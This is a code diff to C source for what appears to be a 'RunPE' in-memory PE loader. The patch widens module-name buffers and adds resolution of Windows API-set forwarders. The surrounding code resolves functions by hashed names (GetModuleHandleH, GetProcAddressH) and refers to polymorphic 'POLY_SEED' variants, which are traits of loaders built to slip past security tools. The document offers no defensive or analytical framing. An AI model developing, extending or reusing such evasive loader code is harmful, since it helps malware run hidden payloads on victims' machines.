@@ -137,15 +137,48 @@ static HMODULE RunPE_LoadDll(const char* dllNameA);
 static FARPROC RunPE_FollowForwarder(PBYTE pBase, DWORD frva, int depth) {
     if (depth > 4) return NULL;
     const char* fwd = (const char*)(pBase + frva);
-    char modName[40];
+    char modName[96];
     int  m = 0;
-    while (*fwd && *fwd != '.' && m < 33) modName[m++] = *fwd++;
+    /* API-set contract names exceed the old 33-char cap:
+     * api-ms-win-core-processthreads-l1-1-1 is 37 chars. */
+    while (*fwd && *fwd != '.' && m < 80) modName[m++] = *fwd++;
     if (*fwd != '.') return NULL;
     fwd++;
     modName[m++]='.'; modName[m++]='d'; modName[m++]='l'; modName[m++]='l';
     modName[m] = '\0';
     HMODULE hTarget = RunPE_LoadDll(modName);
     if (!hTarget) return NULL;
+
+    /* API-set contracts resolve to a host module through the loader's API-set
+     * schema, not through the host's own EAT: kernel32!GetProcessMitigationPolicy
+     * forwards to api-ms-win-core-processthreads-l1-1-1, which LoadLibraryW
+     * maps to KERNEL32 again — walking that EAT loops on the same forwarder.
+     * GetProcAddress on the API-set handle performs the schema resolution. */
+    SIZE_T modLen = custom_strlen(modName);
+    int isApiSet =
+        (modLen >= 11 && custom_memcmp(modName, "api-ms-win-", 11) == 0) ||
+        (modLen >= 7  && custom_memcmp(modName, "ext-ms-", 7) == 0);
+    if (isApiSet) {
+        typedef FARPROC (WINAPI *pfnGetProcAddress_t)(HMODULE, LPCSTR);
+        HMODULE hRes = GetModuleHandleH(g_Hash_kernel32);
+        pfnGetProcAddress_t pGPA = hRes
+            ? (pfnGetProcAddress_t)GetProcAddressH(hRes, g_Hash_GetProcAddress)
+            : NULL;
+        if (!pGPA) {
+            hRes = GetModuleHandleH(g_Hash_kernelbase);
+            pGPA = hRes ? (pfnGetProcAddress_t)GetProcAddressH(hRes, g_Hash_GetProcAddress) : NULL;
+        }
+        if (!pGPA) return NULL;
+
+        if (*fwd == '#') {
+            DWORD ord = 0;
+            fwd++;
+            while (*fwd >= '0' && *fwd <= '9') { ord = ord * 10 + (DWORD)(*fwd - '0'); fwd++; }
+            return pGPA(hTarget, (LPCSTR)(ULONG_PTR)ord);
+        }
+        return pGPA(hTarget, fwd);
+    }
+
     if (*fwd == '#') {
         DWORD ord = 0;
         fwd++;
@@ -210,8 +243,8 @@ static HMODULE RunPE_LoadDll(const char* dllNameA) {
     RunPE_pfnLoadLibW pLLW = (RunPE_pfnLoadLibW)GetProcAddressH(hK32, g_Hash_LoadLibraryW);
     if (!pLLW) return NULL;
 
-    WCHAR w[64]; int i = 0;
-    while (dllNameA[i] && i < 63) { w[i] = (WCHAR)(unsigned char)dllNameA[i]; i++; }
+    WCHAR w[96]; int i = 0;
+    while (dllNameA[i] && i < 95) { w[i] = (WCHAR)(unsigned char)dllNameA[i]; i++; }
     w[i] = L'\0';
 
     /* The PEB lookup is authoritative in every variant; POLY_SEED only changes
